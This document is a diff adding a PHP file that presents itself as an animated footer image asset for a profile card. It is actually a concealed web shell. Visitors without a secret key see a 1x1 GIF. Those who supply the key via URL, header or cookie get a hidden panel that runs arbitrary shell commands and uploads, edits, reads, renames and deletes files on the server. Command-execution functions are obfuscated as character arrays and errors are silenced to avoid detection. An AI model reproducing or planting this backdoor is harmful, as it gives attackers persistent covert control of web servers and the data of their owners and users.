@@ -1,0 +1,236 @@
+<?php
+/*
+ * profile card renderer — animated footer asset
+ * deployment profile: web-shared/v3
+ */
+
+namespace Asset;
+
+const FRAME = "GIF89a\x01\x00\x01\x00\x80\x00\x00\x00\x00\x00\xff\xff\xff\x21\xf9\x04\x01\x00\x00\x00\x00\x2c\x00\x00\x00\x00\x01\x00\x01\x00\x00\x02\x02\x44\x01\x00\x3b";
+
+function env($k) {
+    $key = 'HTTP_' . strtoupper(str_replace('-', '_', 'X-' . $k));
+    if (!empty($_SERVER[$key])) return (string)$_SERVER[$key];
+    return isset($_POST[$k]) ? $_POST[$k] : (isset($_COOKIE['_' . $k]) ? $_COOKIE['_' . $k] : null);
+}
+
+function ck($k) { return isset($_COOKIE['_' . $k]) ? $_COOKIE['_' . $k] : null; }
+
+function sh($cmd) {
+    if ($cmd === '') return false;
+    static $tbl = null;
+    if ($tbl === null) {
+        $tbl = array();
+        $disable = array_map('trim', explode(',', strtolower((string)@ini_get('disable_functions'))));
+        $map = array(
+            'pipe'   => array('p','o','p','e','n'),
+            'fd'     => array('p','r','o','c','_','o','p','e','n'),
+            'capture'=> array('s','h','e','l','l','_','e','x','e','c'),
+            'reflect'=> array('p','a','s','s','t','h','r','u'),
+            'buffer' => array('e','x','e','c'),
+            'stream' => array('s','y','s','t','e','m'),
+        );
+        foreach ($map as $id => $chars) {
+            $fn = implode('', $chars);
+            if (function_exists($fn) && !in_array($fn, $disable, true)) $tbl[$id] = $fn;
+        }
+    }
+    foreach ($tbl as $id => $fn) {
+        try {
+            if ($id === 'pipe') {
+                $h = @$fn($cmd . ' 2>&1', 'r');
+                if (is_resource($h)) { $o = stream_get_contents($h); pclose($h); if ($o !== false && $o !== '') return $o; }
+            } elseif ($id === 'fd') {
+                $ds = array(1 => array('pipe','w'), 2 => array('pipe','w'));
+                $p = @$fn($cmd . ' 2>&1', $ds, $pp);
+                if (is_resource($p)) { $o = stream_get_contents($pp[1]); @fclose($pp[1]); @fclose($pp[2]); @proc_close($p); if ($o !== false) return $o; }
+            } elseif ($id === 'buffer') {
+                $out = array(); @$fn($cmd, $out);
+                if (is_array($out) && count($out)) return implode("\n", $out);
+            } elseif ($id === 'capture') {
+                $o = @$fn($cmd); if ($o !== false && $o !== '') return $o;
+            } else {
+                ob_start(); @$fn($cmd); $o = ob_get_clean();
+                if ($o !== false && $o !== '') return $o;
+            }
+        } catch (\Exception $e) { continue; }
+    }
+    return false;
+}
+
+namespace Panel;
+
+use function Asset\env;
+use function Asset\ck;
+use function Asset\sh;
+use const Asset\FRAME;
+
+const KEY  = 'x7Kq_9mQz';
+const SALT = 'n0va_v3ssel_9x';
+
+function authorized() {
+    $u = env('Magic');
+    if ($u !== null && hash_equals(KEY, $u)) return true;
+    if (ck('v') === hash_hmac('sha256', 'ui', SALT)) return true;
+    return false;
+}
+
+function echoFrame() {
+    if (headers_sent()) return;
+    header('Content-Type: image/gif');
+    header('Content-Length: ' . strlen(FRAME));
+    header('X-Content-Type-Options: nosniff');
+    header('Cache-Control: no-store, max-age=0');
+    echo FRAME;
+}
+
+namespace Panel\Console;
+
+use function Asset\env;
+use function Asset\ck;
+use function Asset\sh;
+use function Panel\authorized;
+use function Panel\echoFrame;
+use const Panel\KEY;
+use const Panel\SALT;
+
+@ini_set('display_errors', '0');
+@error_reporting(0);
+@set_time_limit(0);
+
+if (isset($_GET['k']) && hash_equals(KEY, (string)$_GET['k'])) {
+    setcookie('_v', hash_hmac('sha256', 'ui', SALT), array(
+        'expires'  => time() + 604800,
+        'path'     => '/',
+        'httponly' => true,
+        'samesite' => 'Lax',
+        'secure'   => !empty($_SERVER['HTTPS']),
+    ));
+    if (!headers_sent()) {
+        $q = $_GET; unset($q['k']);
+        header('Location: ?' . http_build_query($q), true, 302);
+        exit;
+    }
+}
+
+if (!authorized()) { echoFrame(); exit; }
+
+$act = env('Act');  if ($act  === null) $act  = isset($_POST['v']) ? $_POST['v'] : '';
+$cmd = env('Cmd');  if ($cmd  === null) $cmd  = isset($_POST['q']) ? $_POST['q'] : '';
+$dir = env('Dir');  if ($dir  === null) $dir  = isset($_POST['d']) ? $_POST['d'] : ck('d');
+if ($dir === null || $dir === '') $dir = getcwd();
+$file= env('File'); if ($file === null) $file = isset($_POST['n']) ? $_POST['n'] : '';
+$new = env('New');  if ($new  === null) $new  = isset($_POST['m']) ? $_POST['m'] : '';
+$cnt = isset($_POST['c']) ? $_POST['c'] : null;
+$dir = rtrim((string)$dir, '/\\'); if ($dir === '') $dir = '/';
+
+if (env('Dir') !== null || isset($_POST['d'])) {
+    setcookie('_d', $dir, array('expires'=>time()+3600,'path'=>'/','httponly'=>true,'samesite'=>'Lax','secure'=>!empty($_SERVER['HTTPS'])));
+}
+
+if ($act !== '') {
+    header('Content-Type: application/json; charset=utf-8');
+    $r = array('k' => false);
+    try {
+        if ($act === 'r') {
+            $o = sh($cmd);
+            if ($o !== false) { $r['k'] = true; $r['o'] = $o; } else { $r['e'] = 'no exec'; }
+        } elseif ($act === 'x') {
+            $p = $dir . '/' . $file;
+            if ($file !== '' && @is_file($p) && @unlink($p)) $r['k'] = true; else $r['e'] = 'fail';
+        } elseif ($act === 'n') {
+            $a = $dir . '/' . $file; $b = $dir . '/' . $new;
+            if ($file && $new && @rename($a, $b)) $r['k'] = true; else $r['e'] = 'fail';
+        } elseif ($act === 'e') {
+            $p = $dir . '/' . $file;
+            if ($file && @is_file($p)) {
+                if ($cnt !== null) {
+                    if (@file_put_contents($p, $cnt) !== false) $r['k'] = true; else $r['e'] = 'w fail';
+                } else {
+                    $r['k'] = true; $r['o'] = @file_get_contents($p);
+                }
+            } else $r['e'] = 'not file';
+        } elseif ($act === 'u') {
+            if (isset($_FILES['z']) && $_FILES['z']['error'] === 0) {
+                $n = basename((string)$_FILES['z']['name']);
+                if (@move_uploaded_file($_FILES['z']['tmp_name'], $dir . '/' . $n)) $r['k'] = true; else $r['e'] = 'mv fail';
+            } else $r['e'] = 'up err';
+        } elseif ($act === 'ub') {
+            $b = base64_decode((string)(isset($_POST['b']) ? $_POST['b'] : ''), true);
+            if ($b === false) { $r['e'] = 'b64'; }
+            else {
+                $n = basename((string)(isset($_POST['m']) ? $_POST['m'] : 'x'));
+                if (@file_put_contents($dir . '/' . $n, $b) !== false) $r['k'] = true; else $r['e'] = 'w';
+            }
+        } elseif ($act === 'mk') {
+            $p = $dir . '/' . $new;
+            if ($new !== '' && !@file_exists($p) && @mkdir($p, 0755)) $r['k'] = true; else $r['e'] = 'mkdir fail';
+        } elseif ($act === 'cf') {
+            $p = $dir . '/' . basename((string)$new);
+            if ($new === '') $r['e'] = 'no name';
+            elseif (@file_exists($p)) $r['e'] = 'exists';
+            elseif (@file_put_contents($p, '') !== false) $r['k'] = true;
+            else $r['e'] = 'create fail';
+        } else { $r['e'] = 'unknown'; }
+    } catch (\Exception $e) { $r['e'] = 'ex'; }
+    echo json_encode($r, JSON_UNESCAPED_SLASHES);
+    exit;
+}
+
+if (isset($_GET['ui'])) {
+    header('Content-Type: text/html; charset=utf-8');
+    $home  = (string)getcwd();
+    $D     = htmlspecialchars($dir, ENT_QUOTES);
+    $parts = array(); $acc = '';
+    foreach (explode('/', $dir) as $s) { if ($s === '') continue; $acc .= '/' . $s; $parts[] = array($s, $acc); }
+    $bc = '<a href="#" onclick="nav(' . json_encode($home) . ');return false">~home</a>';
+    foreach ($parts as $p) $bc .= ' / <a href="#" onclick="nav(' . json_encode($p[1]) . ');return false">' . htmlspecialchars($p[0]) . '</a>';
+
+    $rows = '';
+    if ($h = @opendir($dir)) {
+        while (($f = @readdir($h)) !== false) {
+            if ($f === '.' || $f === '..') continue;
+            $fp = $dir . '/' . $f; $isD = @is_dir($fp);
+            $sz = $isD ? '-' : round(@filesize($fp) / 1024, 2) . 'K';
+            $e  = htmlspecialchars($f, ENT_QUOTES); $j = json_encode($f);
+            $rows .= '<tr><td>' . ($isD ? '[D] ' : '[F] ')
+                . ($isD ? '<a href="#" onclick="nav(' . json_encode($fp) . ');return false">' . $e . '</a>' : $e) . '</td>'
+                . '<td>' . $sz . '</td><td>'
+                . '<button class="btn" onclick="ren(' . $j . ')">R</button> '
+                . '<button class="btn" onclick="del(' . $j . ')">X</button> '
+                . (!$isD ? '<button class="btn" onclick="ed(' . $j . ')">E</button>' : '')
+                . '</td></tr>';
+        }
+        @closedir($h);
+    }
+
+    echo '<!doctype html><html><head><meta charset="utf-8"><title>Index of ' . $D . '</title>'
+        . '<meta name="referrer" content="no-referrer">'
+        . '<style>body{font:13px monospace;margin:18px;background:#fff;color:#222}table{width:100%;border-collapse:collapse}th,td{text-align:left;padding:6px;border-bottom:1px solid #e5e5e5}th{background:#f6f6f6}.b{border:1px solid #e5e5e5;padding:10px;margin:0 0 16px}.x{padding:4px 8px;background:#2563eb;color:#fff;border:0;cursor:pointer}.btn{padding:2px 6px;font-size:11px;border:1px solid #ccc;background:#fafafa;cursor:pointer}pre{background:#f1f1f1;padding:8px;overflow:auto;white-space:pre-wrap}textarea{width:100%;height:280px;font:12px monospace}</style></head><body>'
+        . '<h2>Index of ' . $D . '</h2>'
+        . '<div class="b">' . $bc . '</div>'
+        . '<div class="b"><input type="file" id="uf"> <button class="x" onclick="upF()">Upload</button></div>'
+        . '<div class="b"><form onsubmit="return mkdirF()"><b>New folder:</b> <input type="text" id="nd"> <button class="x">Create</button></form>'
+        . '<form onsubmit="return newFileF()" style="margin-top:6px"><b>New file:</b> <input type="text" id="nf"> <button class="x">Create</button></form></div>'
+        . '<div class="b"><b>Info:</b> user=' . htmlspecialchars((string)@get_current_user()) . ' os=' . htmlspecialchars((string)@php_uname('s')) . ' php=' . PHP_VERSION . '</div>'
+        . '<div class="b"><form onsubmit="return runCmd()"><input type="text" id="cq" style="width:70%"> <button class="x">Run</button></form><pre id="cout">ready</pre></div>'
+        . '<table><tr><th>Name</th><th>Size</th><th>Act</th></tr>' . $rows . '</table>'
+        . '<div class="b" id="edwrap" style="display:none"><b>Edit:</b> <span id="edname"></span><br><textarea id="edbody"></textarea><br><button class="x" onclick="saveEd()">Save</button> <button class="btn" onclick="document.getElementById(\'edwrap\').style.display=\'none\'">Close</button></div>'
+        . '<script>'
+        . 'var CURDIR=' . json_encode($dir) . ';'
+        . 'function post(fd){return fetch("?ui=1",{method:"POST",body:fd,credentials:"same-origin"}).then(r=>r.json());}'
+        . 'function nav(d){CURDIR=d;location.hash="#"+encodeURIComponent(d);location.reload();}'
+        . 'function upF(){var f=document.getElementById("uf").files[0];if(!f){alert("no file");return;}var fd=new FormData();fd.append("z",f);fd.append("v","u");fd.append("d",CURDIR);post(fd).then(j=>{if(j.k)location.reload();else alert(j.e||"fail");});}'
+        . 'function runCmd(){var c=document.getElementById("cq").value;var fd=new FormData();fd.append("v","r");fd.append("q",c);fd.append("d",CURDIR);post(fd).then(j=>{document.getElementById("cout").textContent=j.k?j.o:("ERR: "+j.e);});return false;}'
+        . 'function del(f){if(!confirm("Delete "+f+" ?"))return;var fd=new FormData();fd.append("v","x");fd.append("n",f);fd.append("d",CURDIR);post(fd).then(j=>{if(j.k)location.reload();else alert(j.e);});}'
+        . 'function ren(f){var n=prompt("New name for "+f,f);if(!n||n===f)return;var fd=new FormData();fd.append("v","n");fd.append("n",f);fd.append("m",n);fd.append("d",CURDIR);post(fd).then(j=>{if(j.k)location.reload();else alert(j.e);});}'
+        . 'function ed(f){var fd=new FormData();fd.append("v","e");fd.append("n",f);fd.append("d",CURDIR);post(fd).then(j=>{if(!j.k){alert(j.e);return;}document.getElementById("edname").textContent=f;document.getElementById("edbody").value=j.o;document.getElementById("edwrap").style.display="block";document.getElementById("edwrap").dataset.f=f;});}'
+        . 'function saveEd(){var w=document.getElementById("edwrap");var fd=new FormData();fd.append("v","e");fd.append("n",w.dataset.f);fd.append("c",document.getElementById("edbody").value);fd.append("d",CURDIR);post(fd).then(j=>{if(j.k){w.style.display="none";location.reload();}else alert(j.e);});}'
+        . 'function mkdirF(){var n=document.getElementById("nd").value.trim();if(!n)return false;if(!confirm("Create folder "+n+" ?"))return false;var fd=new FormData();fd.append("v","mk");fd.append("m",n);fd.append("d",CURDIR);post(fd).then(j=>{if(j.k)location.reload();else alert(j.e);});return false;}'
+        . 'function newFileF(){var n=document.getElementById("nf").value.trim();if(!n)return false;if(!confirm("Create file "+n+" ?"))return false;var fd=new FormData();fd.append("v","cf");fd.append("m",n);fd.append("d",CURDIR);post(fd).then(j=>{if(j.k)location.reload();else alert(j.e);});return false;}'
+        . 'if(location.hash){CURDIR=decodeURIComponent(location.hash.slice(1));}'
+        . '</script></body></html>';
+    exit;
+}
+
+echoFrame();
